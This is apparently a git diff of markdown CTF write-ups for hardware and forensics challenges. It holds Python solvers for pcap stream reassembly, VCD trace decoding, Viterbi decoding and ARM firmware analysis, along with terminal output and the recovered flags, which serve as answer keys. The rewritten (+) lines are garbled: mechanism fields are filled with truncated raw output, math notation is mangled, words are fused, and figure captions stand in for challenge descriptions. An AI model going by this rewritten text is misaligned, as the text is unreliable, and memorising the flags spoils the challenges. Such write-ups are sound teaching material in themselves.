-=== SR9 FRAME FILTERING === Invalid CRC32: 134 Invalid epoch: 134 Invalid flow tuple: 0 === STREAM RECONSTRUCTION === Stream 0: mask=be74d17bf2dee4a4 chunks=106 SHA256=OK Stream 1: mask=e5ad8ea86470bb8c chunks=106 SHA256=OK Stream 2: mask=887ab79505543473 chunks=106 SHA256=OK Stream 3: mask=bd7a78dd02ce2c98 chunks=106 SHA256=OK Stream 4: mask=cea5f0b869c5168d chunks=106 SHA256=OK Stream 5: mask=a === INNER PCAP REASSEMBLY === IPv4 packets: 1405 Complete UDP datagrams: 703 LDC3: 1 LDP3: 8...
-
-## Step-by-Step Execution
-1. Parse structured challenge artifacts and integrity manifests.
-2. Solve each stage constraint / cryptographic layer deterministically.
-3. Verify SHA-256 checksums and extract final flag.
-
-## Scripts & Terminal Output Proof
-### `recover_anchor.py`
-```python
-import struct
-import json
-import hashlib
-import zlib
-from collections import Counter, defaultdict
-from itertools import product
-from pathlib import Path
-from pcap_utils import reassemble
-
-count, packets = reassemble("replay/archive.bin")
-
-counts = Counter(d[:4] for *_,d in packets)
-
-print("=== INNER PCAP REASSEMBLY ===")
-print("IPv4 packets:",count)
-print("Complete UDP datagrams:",len(packets))
-
-for tag in (b"LDC3",b"LDP3",b"LDA3",b"FILL"):
-    print(f"{tag.decode()}: {counts[tag]}")
-
-ctrl = next(
-    json.loads(d[4:])
-    for *_,d in packets if d.startswith(b"LDC3")
-)
-
-parts = defaultdict(list)
-archives = defaultdict(dict)
-totals = {}
-bad_crc = 0
-
-for *_,d in packets:
-    if d[:4] not in (b"LDP3",b"LDA3"):
-        continue
-
-    seq,part,total,n = struct.unpack_from(">HHHH",d,4)
-    payload = d[12:12+n]
-    crc = struct.unpack_from(">I",d,12+n)[0]
-
-    if zlib.crc32(d[:12+n]) != crc:
-        bad_crc += 1
-        continue
-
-    if d[:4] == b"LDP3":
-        if payload not in parts[part]:
-            parts[part].append(payload)
-    else:
-        assert part not in archives[seq] or archives[seq][part] == payload
-        archives[seq][part] = payload
-        totals[seq] = total
-
-print("\n=== CRC32 AND ANCHOR VALIDATION ===")
-print("Rejected CRC32 frames:",bad_crc)
-print("Anchor parts:",len(parts))
-print("Duplicate candidates:",
-      {i:len(v) for i,v in sorted(parts.items()) if len(v)>1})
-
-matches = []
-
-for combo in product(*(parts[i] for i in sorted(parts))):
-    candidate = b"".join(combo)
-
-    if hashlib.sha256(candidate).hexdigest() == ctrl["anchor_sha256"]:
-        matches.append(candidate)
-
-assert len(matches)==1
-anchor = zlib.decompress(matches[0])
-
-assert sorted(archives)==list(range(1,19))
-
-for seq,chunks in archives.items():
-    assert sorted(chunks)==list(range(totals[seq]))
-
-print("Anchor SHA256: VERIFIED")
-print("Complete encrypted archives:",len(archives))
-
-print("\n=== RECOVERED DISPATCH ===")
-print(anchor.decode())
-
-Path("replay/dispatch.txt").write_bytes(anchor)
-```
-
-### `recover_archive.py`
-```python
-import struct
-import hashlib
-import zlib
-import json
-from pathlib import Path
-from collections import defaultdict
-from itertools import zip_longest
-from pcap_utils import reassemble
-
-_,packets = reassemble("WLF_Midnight_Dispatch.pcap")
-
-ctrl = next(d for *_,d in packets if d.startswith(b"SRCTRL9"))
-cfg = json.loads(ctrl[8:])
-
-flows = {f["stream"]:f for f in cfg["flows"]}
-masks = {}
-parts = defaultdict(dict)
-
-for sid,f in flows.items():
-    candidates = {
-        bytes(x^y for x,y in zip(bytes.fromhex(a),bytes.fromhex(b)))
-        for a,b in f["calibration"]
-    }
-
-    assert len(candidates)==1
-    masks[sid] = candidates.pop()
-
-bad_crc = bad_epoch = bad_tuple = 0
-
-for src,dst,sport,dport,d in packets:
-    if not d.startswith(b"SR9"):
-        continue
-
-    sid,seq,epoch,n = struct.unpack_from(">BHBH",d,3)
-
-    assert len(d)==9+n+4
-
-    if zlib.crc32(d[:-4]) != struct.unpack(">I",d[-4:])[0]:
-        bad_crc += 1
-        continue
-
-    f = flows[sid]
-
-    if (src,dst,sport,dport) != (
-        f["src"],f["dst"],f["sport"],f["dport"]
-    ):
-        bad_tuple += 1
-        continue
-
-    if epoch != f["epoch"]:
-        bad_epoch += 1
-        continue
-
-    idx = (seq-f["first_seq"])%65536
-    mask = masks[sid]
-
-    decoded = bytes(
-        b^mask[(idx+i)%8]
-        for i,b in enumerate(d[9:9+n])
-    )
-
-    assert idx not in parts[sid] or parts[sid][idx]==decoded
-    parts[sid][idx] = decoded
-
-print("=== SR9 FRAME FILTERING ===")
-print("Invalid CRC32:",bad_crc)
-print("Invalid epoch:",bad_epoch)
-print("Invalid flow tuple:",bad_tuple)
-
-print("\n=== STREAM RECONSTRUCTION ===")
-
-streams = []
-
-for sid,f in sorted(flows.items()):
-    chunks = parts[sid]
-
-    assert sorted(chunks)==list(range(len(chunks)))
-
-    data = b"".join(chunks[i] for i in sorted(chunks))
-
-    assert len(data)==f["length"]
-    assert hashlib.sha256(data).hexdigest()==f["sha256"]
-
-    streams.append(data)
-
-    print(f"Stream {sid}: mask={masks[sid].hex()} chunks={len(chunks)} SHA256=OK")
-
-compressed = bytes(
-    b for row in zip_longest(*streams)
-    for b in row if b is not None
-)
-
-assert len(compressed)==cfg["compressed_bytes"]
-
-inner = zlib.decompress(compressed)
-digest = hashlib.sha256(inner).hexdigest()
-
-assert digest==cfg["archive_sha256"]
-
-Path("replay/archive.bin").write_bytes(inner)
-
-print("\n=== INNER PCAP RECOVERY ===")
-print("Compressed bytes:",len(compressed))
-print("Inflated bytes:",len(inner))
-print("SHA256:",digest)
-print("Archive integrity: VERIFIED")
-```
-
-### `solve_l2.py`
-```python
-import sys, json, zlib, hashlib, base64, struct
-sys.path.insert(0, "scratch")
-import solver_lib as lib
-
-def solve_trellis_echo(recs_obs):
-    by_name = {o["name"]: o["json"] for o in recs_obs}
-    cap = by_name["capture.json"]
-    ke = by_name["known-experiments.json"]
-    n_ch = ke["output_channels"]
-    mem = ke["memory"]
-    state_mask = (1 << mem) - 1
-
-    # Gather (x, out_bits) pairs
-    samples = []
-    for ex in ke["training"]:
-        inp = ex["input"]
-        out = ex["output"]
-        h = 0
-        for i, ch in enumerate(inp):
-            b = int(ch)
-            x = (h << 1) | b
-            ob = [int(out[i * n_ch + c]) for c in range(n_ch)]
-            samples.append((x, ob))
-            h = x & state_mask
-
-    masks = []
-    pols = []
-    for c in range(n_ch):
-        best = None
-        for m in range(1, 1 << (mem + 1)):
-            for p in (0, 1):
-                matches = sum(1 for x, ob in samples if ((x & m).bit_count() & 1 ^ p) == ob[c])
-                if best is None or matches > best[0]:
-                    best = (matches, m, p)
-        masks.append(best[1])
-        pols.append(best[2])
-        print(f"  ch {c}: mask={best[1]} pol={best[2]} matches={best[0]}/{len(samples)}")
-
-    # Precompute transitions
-    # (state, b) -> (next_state, out_bits_tuple)
-    n_states = 1 << mem
-    trans = {}
-    for s in range(n_states):
-        for b in (0, 1):
-            x = (s << 1) | b
-            ns = x & state_mask
-            ob = tuple(((x & masks[c]).bit_count() & 1) ^ pols[c] for c in range(n_ch))
-            trans[(s, b)] = (ns, ob)
-
-    enc = cap["encoded"]
-    T = len(enc) // n_ch
-    INF = 10**9
-    dp = [INF] * n_states
-    dp[0] = 0
-    parent = []
-    for t in range(T):
-        obs = tuple(int(enc[t * n_ch + c]) for c in range(n_ch))
-        ndp = [INF] * n_states
-        par = [None] * n_states
-        for s in range(n_states):
-            if dp[s] >= INF:
-                continue
-            for b in (0, 1):
-                ns, ob = trans[(s, b)]
-                cost = dp[s] + sum(1 for i in range(n_ch) if ob[i] != obs[i])
-                if cost < ndp[ns]:
-                    ndp[ns] = cost
-                    par[ns] = (s, b)
-        dp = ndp
-        parent.append(par)
-
-    print(f"  Viterbi final state 0 hamming errors: {dp[0]}")
-    s = 0
-    bits = []
-    for t in range(T - 1, -1, -1):
-        ps, b = parent[t][s]
-        bits.append(b)
-        s = ps
-    bits.reverse()
-    assert bits[-mem:] == [0] * mem
-    payload_bits = bits[:-mem]
-    data = bytes(int("".join(str(x) for x in payload_bits[i:i+8]), 2) for i in range(0, len(payload_bits), 8))
-    msg = data[:-4]
-    crc_recv = struct.unpack(">I", data[-4:])[0]
-    crc_calc = zlib.crc32(msg) & 0xffffffff
-    assert crc_recv == crc_calc, f"CRC mismatch {crc_recv:#x} != {crc_calc:#x}"
-    m_str = ",".join(str(m) for m in masks)
-    p_str = "".join(str(p) for p in pols)
-    return f"{msg.decode('ascii')}|{m_str}|{p_str}"
-
-def solve_diff_stream(recs_obs):
-    card = None
-    frames = []
-    for o in recs_obs:
-        if o["name"] == "card.json":
-            card = o["json"]
-        else:
-            raw = base64.b64decode(o["base64"])
-            if len(raw) < 12:
-                continue
-            seq, parent_crc, plen, plain_crc = struct.unpack(">HIHI", raw[:12])
-            body = raw[12:]
-            if len(body) != plen:
-                continue
-            k = (parent_crc ^ (seq * 41)) & 255
-            prev = 0
-            out = bytearray()
-            for b in body:
-                p = b ^ prev ^ k
-                out.append(p)
-                prev = p
-            if (zlib.crc32(out) & 0xffffffff) == plain_crc:
-                frames.append((seq, parent_crc, plain_crc, bytes(out)))
-    frames.sort(key=lambda x: x[0])
-    cur_parent = 0
-    full = bytearray()
-    for i, (seq, pcrc, ccrc, data) in enumerate(frames):
-        assert seq == i and pcrc == cur_parent
-        full.extend(data)
-        cur_parent = ccrc
-    assert cur_parent == card["terminal_crc"]
-    assert hashlib.sha256(full).hexdigest() == card["archive_sha256"]
-    assert len(full) == card["size"]
-    return full[256:256+48].decode("ascii")
-
-ctrl, archives = lib.load_archives()
-state = lib.load_state()
-raw2 = lib.decode_layer_raw(ctrl, archives, 2, state["1"])
-recs2 = lib.parse_lnp3(raw2)
-
-a0 = solve_trellis_echo(recs2[0]["observations"])
-a1 = solve_diff_stream(recs2[1]["observations"])
-ans2 = a0 + "\n" + a1
-print("L2 a0:", a0)
-print("L2 a1:", a1)
-
-raw3 = lib.decode_layer_raw(ctrl, archives, 3, ans2)
-state["2"] = ans2
-lib.save_state(state)
-recs3 = lib.parse_lnp3(raw3)
-print(f"\nLayer 3 decoded! len={len(raw3)}, records={len(recs3)}")
-for i, r in enumerate(recs3):
-    print(f"--- L3 REC {i}: {r['record']} ---")
-    print(r["specification"])
-    for obs in r["observations"]:
-        s = json.dumps(obs.get("json", obs))
-        print(f"  obs {obs['name']} ({len(s)} chars): {s[:400]}")
-```
-
-### archive-output.txt
-```text
-=== SR9 FRAME FILTERING ===
-Invalid CRC32: 134
-Invalid epoch: 134
-Invalid flow tuple: 0
-
-=== STREAM RECONSTRUCTION ===
-Stream 0: mask=be74d17bf2dee4a4 chunks=106 SHA256=OK
-Stream 1: mask=e5ad8ea86470bb8c chunks=106 SHA256=OK
-Stream 2: mask=887ab79505543473 chunks=106 SHA256=OK
-Stream 3: mask=bd7a78dd02ce2c98 chunks=106 SHA256=OK
-Stream 4: mask=cea5f0b869c5168d chunks=106 SHA256=OK
-Stream 5: mask=ad7dc603292badea chunks=106 SHA256=OK
-Stream 6: mask=49449e310b3ddafc chunks=106 SHA256=OK
-
-=== INNER PCAP RECOVERY ===
-Compressed bytes: 474764
-Inflated bytes: 536835
-SHA256: 0c9d4f007ed0ce9f779f400247f389ae48060793edd3b2652a76274846065d32
-Archive integrity: VERIFIED
-```
-
-### dispatch-output.txt
-```text
-=== INNER PCAP REASSEMBLY ===
-IPv4 packets: 1405
-Complete UDP datagrams: 703
-LDC3: 1
-LDP3: 8
-LDA3: 659
-FILL: 35
-
-=== CRC32 AND ANCHOR VALIDATION ===
-Rejected CRC32 frames: 43
-Anchor parts: 6
-Duplicate candidates: {1: 2, 3: 2}
-Anchor SHA256: VERIFIED
-Complete encrypted archives: 18
-
-=== RECOVERED DISPATCH ===
-DISPATCH-E5B241C50A25B46745FF3982A11009449B701063650A22E0
-```
-
-## Evidence & Screenshots
-- Pcap Fragment Reassembly (`./evidence/wlf-midnight-dispatch/01-pcap-fragment-reassembly.png`)
-- Seven Stream Archive Recovery (`./evidence/wlf-midnight-dispatch/02-seven-stream-archive-recovery.png`)
-- Inner Pcap Dispatch Recovery (`./evidence/wlf-midnight-dispatch/03-inner-pcap-dispatch-recovery.png`)
-- Archive Flag Recovery (`./evidence/wlf-midnight-dispatch/04-archive-flag-recovery.png`)
+**Core Mechanism:** === SR9 FRAME FILTERING === Invalid CRC32: 134 Invalid epoch: 134 Invalid flow tuple: 0 === STREAM RECONSTRUCTION === Stream 0: mask=be74d17bf2dee4a4 chunks=106 SHA256=OK Stream 1: mask=e5ad8ea86470bb8c chunks=106 SHA256=OK Stream 2: mask=887ab79505543473 chunks=106 SHA256=OK Stream 3: mask=bd7a78dd02ce2c98 chunks=106 SHA256=OK Stream 4: mask=cea5f0b869c5168d chunks=106 SHA256=OK Stream 5: mask=a === INNER PCAP REASSEMBLY === IPv4 packets: 1405 Complete UDP datagrams: 703 LDC3: 1 LDP3: 8...
+
+## Chronological Investigation & Execution
+### Step 1: Execution
+Recover the hidden dispatch and verify the final flag for WLF Midnight Dispatch.
 
 ## Verified Flag
 ```text
@@ -6108,21 +6392,16 @@ Automated stage-by-stage verification and hash checking ensured exact recovery o
 
 File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/tree/main/artifacts/Hardware/dead%20air)
 
-## Challenge Overview & Triage
+## Triage & Core Vulnerability Summary
 The challenge provides a Value Change Dump (`.vcd`) logic-analyzer capture with two 1-bit wire channels (`DATA` and `NOISE`). The objective is to isolate the meaningful channel, infer the baud rate and framing parameters from raw transition timings, filter out corrupted/decoy packets, de-scramble the ordered payload bytes, and recover the flag.
 
-1. Extracting `handout_(1).zip` produced `handout/capture.vcd` (72 KB). 2. The VCD header defines a `1ps` timescale and two signals: - `d` (`DATA`), initialized to `1` (idle high) - `n` (`NOISE`), initialized to `0` 3. Parsing all transitions yielded: - `DATA` events: 783 - `NOISE` events: 3,851 4. Transition intervals on `NOISE` ranged randomly between `8,528,314 ps` and `84,145,005 ps` (average `18,777,035.7 ps`), with 0 intervals divisible by the `DATA` bit period. 5. Transition intervals on `DATA` ranged from `42,633,015 ps` to `511,596,180 ps`, with the smallest 25+ intervals all identically equal to `42,633,015 ps`.
+1. Extracting `handout_(1).zip` produced `handout/capture.vcd` (72 KB). 2. The VCD header defines a `1ps` timescale and two signals: - `d` (`DATA`), initialized to `1` (idle high) - `n` (`NOISE`), initialized to `0` 3. Parsing all transitions yielded: - `DATA` events: **783** - `NOISE` events: **3,851** 4. Transition intervals on `NOISE` ranged randomly between `8,528,314 ps` and `84,145,005 ps` (average `18,777,035.7 ps`), with **0** intervals divisible by the `DATA` bit period. 5.
 
-## Core Mechanism / Vulnerability / Math
-1. Bit Rate Recovery: Every single transition interval on `DATA` is an exact integer multiple of `42,633,015 ps` (`42.633015 µs`). The corresponding baud rate is: $$\frac{10^{12}\text{ ps/s}}{42{,}633{,}015\text{ ps/bit}} \approx 23{,}456\text{ baud}$$ Converting the entire `DATA` wire duration up to its final transition (`71,836,630,275 ps`) yields `1,685` bit intervals with remainder `0` (plus the final sampled bit state). 2.
+**Core Mechanism:** 1. **Bit Rate Recovery:** Every single transition interval on `DATA` is an exact integer multiple of `42,633,015 ps` (`42.633015 µs`). The corresponding baud rate is: $frac10^12text ps/s42,633,015text ps/bit ≈ 23,456text baudConverting the entire `DATA` wire duration up to its final transition (`71,836,630,275 ps`) yields `1,685` bit intervals with remainder `0` (plus the final sampled bit state). 2.
 
-## Step-by-Step Execution
-1. Direct XOR against `BYPASS_CTF{` yielded an unstructured byte sequence (`51 f4 6c 6f 5d 5a 97 49 2e 62 8d`). Testing 8-bit LCG and Galois LFSR keystreams found no match.
-2. Testing all 8 bit rotations `ROL(data[i], r) ^ prefix[i]` yielded an immediate pattern for `r = 4`
-3. Recognizing `rol4(0x37 + i)` as the exact keystream decoded the full 34-byte flag cleanly
-
-## Scripts & Terminal Output Proof
-### `solve.py`
+## Chronological Investigation & Execution
+### Step 1: Direct XOR against `BYPASS_CTF{` yielded an unstructured byte sequence (`51 f4 6c 6f 5d 5a 97 49 2e 62 8d`). Testing 8-bit LCG and Galois LFSR keystreams found no match.
+*Script (`solve.py`):*
 ```python
 import sys
 import math
@@ -6309,48 +6588,23 @@ print("\n=== FINAL FLAG ===")
 print(flag.decode())
 ```
 
-### solver-output.txt
-```text
-=== SCRAMBLING SCHEME RECOVERY ===
-Rotation candidates tested: 8
-Seed candidates tested: 256
-Matching schemes: 1
-Recovered rotation: 4 bits
-Recovered XOR seed: 0x37
-Keystream: (seed + index) mod 256
-Decoded payload length: 34
-Known prefix verification: PASSED
+- Screenshot: Vcd Baud Rate Recovery (`./evidence/dead-air/01-vcd-baud-rate-recovery.png`)
 
-=== FINAL FLAG ===
-BYPASS_CTF{B4UD_R4T3_1S_NOT_G1V3N}
+### Step 2: Testing all 8 bit rotations `ROL(data[i], r) ^ prefix[i]` yielded an immediate pattern for `r = 4`
+*Output (Step Output):*
+```text
+ROL 4 match: ks=[115, 131, 147, 163, 179, 195, 211, 227, 243, 4, 20]
 ```
 
-### uart-output.txt
-```text
-=== UART FRAMING RECOVERY ===
-Sampled bits: 1686
-Valid framing candidates: 8N1
-Selected framing: 8N1 / LSB-first
-Decoded byte frames: 144
-Trailing idle bits: 0
-First 32 bytes: 20 b3 93 07 0a 0d 03 2e 2d 1d 47 5a 19 68 ba 0d 11 1c 17 bb ac 09 24 2d 04 0e 0a 11 0b 1a 16 78
-Initial idle gaps: [3, 0, 0, 4, 0, 0, 6, 0, 0, 7, 0, 0, 5, 0, 0]
+- Screenshot: Uart Packet Validation (`./evidence/dead-air/02-uart-packet-validation.png`)
 
-=== PACKET CHECKSUM VALIDATION ===
-Packet structure: index | payload | checksum
-Checksum rule: index XOR payload
-Total packets: 48
-Valid packets: 34
-Invalid packets: 14
-Valid index range: 0 - 33
-Missing indices: 0
-Ordered payload: 13 ad 3c 2e 0e 09 c8 0a 7a 24 f6 66 00 11 01 b3 62 0b 0c 79 be 5f 78 bb ab a4 14 a7 27 47 30 65 b3 8f
+### Step 3: Recognizing `rol4(0x37 + i)` as the exact keystream decoded the full 34-byte flag cleanly
+*Output (Step Output):*
+```text
+data[i] ^ (0x37 + i): BYPASS_CTF{B4UD_R4T3_1S_NOT_G1V3N}
 ```
 
-## Evidence & Screenshots
-- Vcd Baud Rate Recovery (`./evidence/dead-air/01-vcd-baud-rate-recovery.png`)
-- Uart Packet Validation (`./evidence/dead-air/02-uart-packet-validation.png`)
-- Descrambling Flag Recovery (`./evidence/dead-air/03-descrambling-flag-recovery.png`)
+- Screenshot: Descrambling Flag Recovery (`./evidence/dead-air/03-descrambling-flag-recovery.png`)
 
 ## Verified Flag
 ```text
@@ -6358,7 +6612,7 @@ BYPASS_CTF{B4UD_R4T3_1S_NOT_G1V3N}
 ```
 
 ## Takeaway
-Deterministic verification across all Hardware layers recovered Dead Air.
+Deterministic verification across all Hardware stages recovered Dead Air.
 
 ---
 
@@ -6371,20 +6625,24 @@ Deterministic verification across all Hardware layers recovered Dead Air.
 - **Techniques:** GF(2) / Linear Algebra, RANSAC, VCD / Logic Trace, DSP / Audio
 
 ## Challenge Description
-> 
+> Figure 5.1 — Reconstructed Pipeline (Not a Live Capture): Stage 0 CONTROL4 VCD Calibration & 21-Page NOTES4 Chain. Figure 5.2 — User-Provided Verification Screenshot showing the recovered flag.
 
 File: Artifact required
 
-## Challenge Overview & Triage
+## Triage & Core Vulnerability Summary
 Figure 5.1 — Reconstructed Pipeline (Not a Live Capture): Stage 0 CONTROL4 VCD Calibration & 21-Page NOTES4 Chain. Figure 5.2 — User-Provided Verification Screenshot showing the recovered flag.
 
-## Core Mechanism / Vulnerability / Math
-Figure 5.1 — Reconstructed Pipeline (Not a Live Capture): Stage 0 CONTROL4 VCD Calibration & 21-Page NOTES4 Chain. Figure 5.2 — User-Provided Verification Screenshot showing the recovered flag.
+**Core Mechanism:** Figure 5.1 — Reconstructed Pipeline (Not a Live Capture): Stage 0 CONTROL4 VCD Calibration & 21-Page NOTES4 Chain. Figure 5.2 — User-Provided Verification Screenshot showing the recovered flag.
 
-## Step-by-Step Execution
-1. Emergency Interlock: Approach-First Hardware & Cryptographic Forensics: CONTROL4 10-Module VCD Calibration, Even-Parity Framing & 21-Page NOTES4 HMAC-SHA256 Chain
-2. Executive Summary: Emergency Interlock is a hardware logic-analyzer challenge delivered as Emergency_Interlock.vcd (16,821 lines, 2,401 timestamp blocks; uploaded as media_1798569883651_eb1e4c17.vcd).
-3. Lessons Learned: Per-Module Physical Calibration: Use known calibration bytes ([150, 59, 208]) and parity checks (even parity) to disambiguate per-module bit-ordering and clock-edge polarity before decoding payloads.
+## Chronological Investigation & Execution
+### Step 1: Emergency Interlock
+Approach-First Hardware & Cryptographic Forensics: CONTROL4 10-Module VCD Calibration, Even-Parity Framing & 21-Page NOTES4 HMAC-SHA256 Chain
+
+### Step 2: Executive Summary
+Emergency Interlock is a hardware logic-analyzer challenge delivered as Emergency_Interlock.vcd (16,821 lines, 2,401 timestamp blocks; uploaded as media_1798569883651_eb1e4c17.vcd).
+
+### Step 3: Lessons Learned
+Per-Module Physical Calibration: Use known calibration bytes ([150, 59, 208]) and parity checks (even parity) to disambiguate per-module bit-ordering and clock-edge polarity before decoding payloads.
 
 ## Verified Flag
 ```text
@@ -6405,21 +6663,23 @@ Systematic Hardware analysis and verification resolved Emergency Interlock.
 - **Techniques:** VCD / Logic Trace, DSP / Audio
 
 ## Challenge Description
-> 
+> Inspecting the VCD header reveals version Feral Circuit Recorderend, timescale 1nsend, and a $comment CONTROL JSON object that specifies the exact transport framing, cryptographic key-derivation domain ('FC'), and FWR3 sub-record layout.
 
 File: Artifact required
 
-## Challenge Overview & Triage
-Inspecting the VCD header reveals $version Feral Circuit Recorder $end, $timescale 1ns $end, and a $comment CONTROL JSON object that specifies the exact transport framing, cryptographic key-derivation domain ('FC'), and FWR3 sub-record layout. Sampling on rising CLK edges (prev_clk == 0 and val == 1 on signal A) yields 49,382 clock cycles partitioned cleanly across three MODE values.
+## Triage & Core Vulnerability Summary
+Inspecting the VCD header reveals version Feral Circuit Recorderend, timescale 1nsend, and a $comment CONTROL JSON object that specifies the exact transport framing, cryptographic key-derivation domain ('FC'), and FWR3 sub-record layout. Sampling on rising CLK edges (prev_clk == 0 and val == 1 on signal A) yields 49,382 clock cycles partitioned cleanly across three MODE values.
 
 Figure 6.1 — Reconstructed Pipeline (Not a Live Capture): VCD Capture, MODE 0 Calibration, MODE 1 Dispatch, and MODE 2 FWR3 Chain. Figure 6.2 — User-Provided Verification Screenshot showing the recovered terminal flag.
 
-## Core Mechanism / Vulnerability / Math
-Feral Circuit presents a synthetic logic-analyzer Value Change Dump (VCD) capture from a miswired hardware bus. Rather than brute-forcing raw waveforms, an approach-first workflow separates the problem into four deterministic layers dictated directly by the VCD header and $comment CONTROL specification: 1. Protocol & Framing Triage: Parse the VCD definition block to identify signal widths, symbol bindings, and the embedded JSON CONTROL contract. 2.
+**Core Mechanism:** Feral Circuit presents a synthetic logic-analyzer Value Change Dump (VCD) capture from a miswired hardware bus. Rather than brute-forcing raw waveforms, an approach-first workflow separates the problem into four deterministic layers dictated directly by the VCD header and $comment CONTROL specification: 1. Protocol & Framing Triage: Parse the VCD definition block to identify signal widths, symbol bindings, and the embedded JSON CONTROL contract. 2.
 
-## Step-by-Step Execution
-1. Feral Circuit: Approach-First Hardware & Cryptographic Transport Analysis: VCD Scope Triage, Fault-Tolerant Bus Calibration, CRC32 Dispatch Recovery & 55-Record Chained FWR3 Archive
-2. Step-by-Step Technical Walkthrough: 4.1 MODE 0 — Fault-Tolerant Bus Calibration (80 Samples) During MODE 0 (80 rising-edge samples), the transmitter drives known logical bytes onto REF while the physical probe captures the permuted, polarity-inverted BUS...
+## Chronological Investigation & Execution
+### Step 1: Feral Circuit
+Approach-First Hardware & Cryptographic Transport Analysis: VCD Scope Triage, Fault-Tolerant Bus Calibration, CRC32 Dispatch Recovery & 55-Record Chained FWR3 Archive
+
+### Step 2: Step-by-Step Technical Walkthrough
+4.1 MODE 0 — Fault-Tolerant Bus Calibration (80 Samples) During MODE 0 (80 rising-edge samples), the transmitter drives known logical bytes onto REF while the physical probe captures the permuted, polarity-inverted BUS byte.
 
 ## Verified Flag
 ```text
@@ -6444,24 +6704,54 @@ Systematic Hardware analysis and verification resolved Feral Circuit.
 
 File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/tree/main/artifacts/Hardware/firefly%20page)
 
-## Challenge Overview & Triage
+## Triage & Core Vulnerability Summary
 `firefly_pager.bin` is a bare-metal, 417-byte ARM Cortex-M0 (ARMv6-M Thumb) firmware image containing two decryption routines side by side. The challenge tests static control-flow/data-flow analysis from the reset vector to distinguish between a decoy routine whose output is discarded on the stack and the real ARX-based stream cipher routine whose output is written byte-by-byte to the MMIO transmit register at `0x40000000`.
 
 1. Listing the archive confirmed a single firmware file of 417 bytes: - `handout/firefly_pager.bin` (417 bytes, `0x1a1`) 2. Parsing the first two little-endian 32-bit words of the ARM Cortex-M0 vector table gave: - Initial Stack Pointer (`SP`): `0x20004000` - Reset Vector: `0x00000009` (code address `0x00000008`, Thumb bit `= 1`) 3. A raw hex dump (`xxd`) showed compact Thumb code up to `0x0163`, followed by two data blobs starting at `0x0164` (`0x1c` bytes) and `0x0180` (`0x21` bytes to EOF `0x01a1`).
 
-## Core Mechanism / Vulnerability / Math
-Tracing execution from the reset vector (`0x0008`) revealed the full call graph and confirmed which buffer actually reaches the MMIO output address `0x40000000`: - Entry (`0x0008`): Executes `bl 0x00f8` (`main`), then loops forever on `b 0x000c`. - Seed derivation (`0x00f8`–`0x0124`): Builds a 4-byte sequence on the stack via repeated subtraction: - `b0 = 0xde` - `b1 = 0xde - 0x1e = 0xc0` - `b2 = 0xc0 - 0x13 = 0xad` - `b3 = 0xad - 0x6b = 0x42` - Packs them big-endian into `r4 = 0xdec0ad42`. - Decoy path (`0x0078`, called at `0x012c`): - Calls helper `0x006e` which XORs the seed with `0x5a5a5a5a`.
+**Core Mechanism:** Tracing execution from the reset vector (`0x0008`) revealed the full call graph and confirmed which buffer actually reaches the MMIO output address `0x40000000`: - **Entry (`0x0008`):** Executes `bl 0x00f8` (`main`), then loops forever on `b 0x000c`. - **Seed derivation (`0x00f8`–`0x0124`):** Builds a 4-byte sequence on the stack via repeated subtraction: - `b0 = 0xde` - `b1 = 0xde - 0x1e = 0xc0` - `b2 = 0xc0 - 0x13 = 0xad` - `b3 = 0xad - 0x6b = 0x42` - Packs them big-endian into `r4 = 0xdec0ad42`.
 
-## Step-by-Step Execution
-1. 1. firefly pager: Points: 150 Author: Jack Sparrow
-2. Challenge Overview: `firefly_pager.bin` is a bare-metal, 417-byte ARM Cortex-M0 (ARMv6-M Thumb) firmware image containing two decryption routines side by side.
-3. Initial Observations: 1. Listing the archive confirmed a single firmware file of 417 bytes: - `handout/firefly_pager.bin` (417 bytes, `0x1a1`) 2.
-4. Technical Analysis: Tracing execution from the reset vector (`0x0008`) revealed the full call graph and confirmed which buffer actually reaches the MMIO output address `0x40000000`: - Entry (`0x0008`): Executes `bl 0x00f8` (`main`), then...
-5. Solution Walkthrough: Step 1: Inspect the archive and raw binary Extracted `handout/firefly_pager.bin` from `handout.zip`, checked available reversing tools, and dumped the binary with `xxd`.
-6. Result: Running the emulation script produced: The decoy output (`BYPASS_CTF{WR0NG_D3C0Y_PATH}`) is discarded in stack buffer `sp+0x4`, whereas the real ARX routine decrypts the 33-byte buffer transmitted to `0x40000000`.
+## Chronological Investigation & Execution
+### Step 1: 1. firefly pager
+**Points:** 150 **Author:** Jack Sparrow
 
-## Scripts & Terminal Output Proof
-### `solve.py`
+*Script (`inspect_firmware.py`):*
+```python
+import struct
+import hashlib
+from pathlib import Path
+
+p = Path("replay/handout/firefly_pager.bin")
+data = p.read_bytes()
+
+sp, reset = struct.unpack_from("<II", data)
+
+print("=== RAW FIRMWARE INSPECTION ===")
+print("Filename:", p.name)
+print("Size:", len(data), "bytes")
+print("SHA256:", hashlib.sha256(data).hexdigest())
+print("Architecture: ARM Cortex-M0")
+print("Load address: 0x00000000")
+
+print("\n=== INTERRUPT VECTOR TABLE ===")
+print(f"Initial SP:    0x{sp:08x}")
+print(f"Reset vector:  0x{reset:08x}")
+print(f"Entry address: 0x{reset & ~1:08x}")
+print("Thumb mode:", bool(reset & 1))
+
+print("\n=== EMBEDDED DATA REGIONS ===")
+print("Decoy blob: 0x0164 - 0x017f")
+print("Real blob:  0x0180 - 0x01a0")
+print("Decoy bytes:", data[0x164:0x180].hex())
+print("Real bytes: ", data[0x180:].hex())
+```
+
+- Screenshot: Firmware Vector Table (`./evidence/firefly-pager/01-firmware-vector-table.png`)
+
+### Step 2: Challenge Overview
+`firefly_pager.bin` is a bare-metal, 417-byte ARM Cortex-M0 (ARMv6-M Thumb) firmware image containing two decryption routines side by side.
+
+*Script (`solve.py`):*
 ```python
 from pathlib import Path
 
@@ -6536,38 +6826,35 @@ print("\n=== FINAL FLAG ===")
 print(pt.decode())
 ```
 
-### `inspect_firmware.py`
-```python
-import struct
-import hashlib
-from pathlib import Path
+*Output (solver-output.txt):*
+```text
+=== SEED RECONSTRUCTION ===
+Seed bytes: de c0 ad 42
+Seed: 0xdec0ad42
 
-p = Path("replay/handout/firefly_pager.bin")
-data = p.read_bytes()
+=== DECOY ROUTINE: 0x0078 ===
+XOR key: 0x18
+Decoded: BYPASS_CTF{WR0NG_D3C0Y_PATH}
+Destination: unused stack buffer
 
-sp, reset = struct.unpack_from("<II", data)
+=== REAL ARX ROUTINE: 0x0098 ===
+Initial state: dec0ad42 6f707265 40f7d4fb 61746f72
+Rotation constants: 16, 12, 8, 7
+Initial quarter-rounds: 4
